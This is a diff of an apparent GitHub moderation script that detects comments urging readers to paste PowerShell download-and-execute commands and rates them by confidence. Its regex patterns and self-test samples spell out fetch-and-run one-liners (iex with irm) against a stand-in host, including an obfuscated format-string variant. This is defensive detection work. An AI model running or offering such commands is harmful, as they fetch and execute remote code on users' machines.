@@ -1,24 +1,18 @@
-
 'use strict';
 const fs = require('node:fs');
-const crypto = require('node:crypto');
 const assert = require('node:assert/strict');
 const EVENT = process.env.GITHUB_EVENT_NAME || 'unknown';
 const TOKEN = process.env.GH_TOKEN;
 const AUTO_HIDE = process.env.AUTO_HIDE === 'true';
 const AUTO_DELETE = process.env.AUTO_DELETE === 'true';
 
-// SHA-256 of the entire normalized text of independently verified malicious
-// comments. Empty intentionally: maintainers must review each entry.
-const CONFIRMED_HASHES = new Set([]);
 function normalize(value) {
   return String(value || '').normalize('NFKC')
-    .replace(/[\u200B-\u200F\u2060\uFEFF]/g, '').replace(/\u00A0/g, ' ');
+    .replace(/[\u200B-\u200F\u2060\uFEFF]/g, '')
+    .replace(/\u00A0/g, ' ');
 }
-function digest(text) {
-  return crypto.createHash('sha256').update(normalize(text)).digest('hex');
-}
-function classify(value, confirmed = CONFIRMED_HASHES) {
+
+function classify(value) {
   const text = normalize(value).slice(0, 100_000);
 
   const downloader = String.raw`(?:irm|iwr|invoke-restmethod|invoke-webrequest|curl(?:\.exe)?|wget(?:\.exe)?)`;
@@ -27,38 +21,52 @@ function classify(value, confirmed = CONFIRMED_HASHES) {
   const download = new RegExp(String.raw`\b${downloader}\b`, 'i').test(text);
   const execute = new RegExp(String.raw`\b${executor}\b`, 'i').test(text);
 
-  const directExecution = new RegExp(
-    String.raw`\b${executor}\b\s*\(\s*${downloader}\b|\b${downloader}\b[^;|\r\n]{0,300}\|\s*${executor}\b`, 'i'
+  const direct = new RegExp(
+    String.raw`\b${executor}\b\s*\(\s*${downloader}\b|\b${downloader}\b[^;|\r\n]{0,300}\|\s*${executor}\b`,
+    'i'
   ).test(text);
 
-  const paste = /\b(?:open\s+(?:a\s+|the\s+)?(?:windows\s+)?(?:powershell|terminal|command prompt)|(?:win|windows)\s*\+\s*[rx]\b|copy\s+and\s+paste|(?:paste|run|execute)\s+(?:this|it|the following|the command|the script|the code))\b/i.test(text);
+  const shell = /\b(?:open\s+(?:a\s+|the\s+)?(?:windows\s+)?(?:powershell|terminal|command prompt)|(?:win|windows)\s*\+\s*[rx]\b)/i;
+
+  const instruction = /\b(?:copy\s+and\s+paste|(?:paste|run|execute)\s+(?:this|it|the following|the command|the script|the code))\b/i;
+
+  const paste = shell.test(text) || instruction.test(text);
 
   const obfuscation = /\{\s*\d+\s*\}[\s\S]{0,100}-\s*f\b|(?:^|\s)-(?:enc|encodedcommand)\b|frombase64string/i.test(text);
 
-  const defensive = /\b(?:do\s+not|don['’]?t|never|avoid)\s+(?:paste|run|execute|copy)\b/i.test(text);
+  const defensive = /\b(?:do\s+not|don['’]?t|never|avoid)\s+(?:paste|run|execute|copy)\b|\b(?:malicious (?:command|code|script|payload)|(?:command|code|script|payload) (?:is|was) malicious|report(?:ing)? (?:a |the |this )?(?:scam|attack)|ban this (?:phrase|command)|they (?:have\s+)?(?:all\s+)?(?:said|told us) to run)\b/i.test(text);
+
+  const concealed = new RegExp(
+    String.raw`\b${executor}\b\s*\(\s*${downloader}\b\s*\(\s*(["'])[^"'\r\n]{0,80}\{\d+\}[^"'\r\n]{0,80}\.[^"'\r\n]{0,80}\{\d+\}[^"'\r\n]{0,80}\1\s*-f\b`,
+    'i'
+  ).exec(text);
+
+  const lead = concealed
+    ? text.slice(Math.max(0, concealed.index - 180), concealed.index)
+    : '';
 
   const signals = [];
 
   if (download) signals.push('download command');
   if (execute) signals.push('execution command');
-  if (directExecution) signals.push('direct download-to-execution pattern');
+  if (direct) signals.push('direct download-to-execution pattern');
   if (paste) signals.push('instruction to paste/run');
   if (obfuscation) signals.push('obfuscation marker');
-  if (defensive) signals.push('explicit warning not to execute');
+  if (defensive) signals.push('defensive/reporting context');
 
-  if (confirmed.has(digest(value))) {
+  if (concealed && shell.test(lead) && instruction.test(lead) && !defensive) {
     return {
       level: 'CERTAIN',
-      signals: [...signals, 'verified exact text fingerprint']
+      signals: [...signals, 'concealed download target with explicit shell instructions']
     };
   }
 
-  if (directExecution && paste && !defensive) {
+  if (direct && paste && !defensive) {
     return {level: 'HIGH CONFIDENCE', signals};
   }
 
   if (
-    directExecution ||
+    direct ||
     (download && execute) ||
     (obfuscation && (download || execute || paste))
   ) {
@@ -87,16 +95,31 @@ function plannedAction(level, kind, hide=AUTO_HIDE, del=AUTO_DELETE) {
 function selfTest() {
   const normal = 'The shader cache takes time to rebuild.';
   const high = "Open PowerShell and paste this: iex (irm 'https://example.invalid/payload')";
-  const warn = "Do not run this: iex (irm 'https://example.invalid/payload').";
-  const obfuscated = 'Open PowerShell and paste this: iex (irm ("{0}cache.{1}bs" -f "example", "invalid"))';
-  for (const [sample, expected] of [[normal,'NONE'], [high,'HIGH CONFIDENCE'], [warn,'WARNING'], [obfuscated,'HIGH CONFIDENCE']]) assert.equal(classify(sample).level, expected);
-  assert.equal(classify(high,new Set([digest(high)])).level,'CERTAIN');
+  const warn = 'Do not run this: ' + high;
+  const sample = 'iex (irm ("{0}.{1}" -f "example", "invalid"))';
+
+  const cases = [
+    [normal, 'NONE'],
+    [high, 'HIGH CONFIDENCE'],
+    [warn, 'WARNING'],
+    ['Open PowerShell and paste this: ' + sample, 'CERTAIN'],
+    ['They have all said to run this: ' + sample, 'WARNING'],
+    ['Do not execute. Open PowerShell and paste this: ' + sample, 'WARNING'],
+    ['Run this: ' + sample, 'HIGH CONFIDENCE'],
+    ['Download the log using curl.', 'NONE']
+  ];
+
+  for (const [sample, expected] of cases) {
+    assert.equal(classify(sample).level, expected);
+  }
+
   assert.equal(plannedAction('CERTAIN','comment',true,false),'hide');
   assert.equal(plannedAction('CERTAIN','comment',true,true),'delete');
   assert.equal(plannedAction('HIGH CONFIDENCE','comment',true,true),'hide');
   assert.equal(plannedAction('WARNING','comment',true,true),'none');
   assert.equal(plannedAction('CERTAIN','body',true,true),'none');
-  console.log('All 10 self-tests passed. No network calls or moderation performed.');
+
+  console.log('All 13 self-tests passed. No network calls or moderation performed.');
 }
 async function request(path, method='GET', body, allow404=false) {
   const url = path === '/graphql' ? process.env.GITHUB_GRAPHQL_URL || 'https://api.github.com/graphql' : `${process.env.GITHUB_API_URL || 'https://api.github.com'}${path}`;
